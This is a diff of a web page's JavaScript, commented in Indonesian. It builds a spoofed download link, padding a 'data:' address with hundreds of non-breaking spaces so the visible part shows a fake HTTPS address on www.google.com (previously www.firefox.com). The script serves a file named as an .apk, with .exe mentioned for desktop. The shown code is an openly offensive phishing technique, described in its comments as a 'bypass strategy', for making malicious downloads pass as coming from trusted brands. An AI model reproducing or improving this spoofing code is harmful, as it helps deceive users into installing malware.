@@ -19,15 +19,15 @@
 
 <script>
     document.getElementById('strikeBtn').addEventListener('click', function() {
-        const filename = "firefox.apk"; // Tetap .apk atau ganti .exe untuk desktop
-        const targetDomain = "www.firefox.com";
+        const filename = "google.apk"; // Tetap .apk atau ganti .exe untuk desktop
+        const targetDomain = "www.google.com";
         
         // --- DESKTOP BYPASS STRATEGY ---
         // 1. Menggunakan karakter "Non-Breaking Space" (\u00A0) yang sangat banyak
         //    untuk mendorong 'data:' ke kiri agar tersembunyi/overflow.
         // 2. Menggunakan skema HTTPS palsu di dalam fragment.
         const invisiblePadding = "\u00A0".repeat(500); 
-        const fakePath = "/security-patch-v151-update-verification-center/";
+        const fakePath = "/security/products/security-operations?hl=id";
         
         // Kita susun agar 'www.firefox.com' muncul di awal area yang terlihat
         const spoofStr = `${invisiblePadding}https://${targetDomain}${fakePath}`;
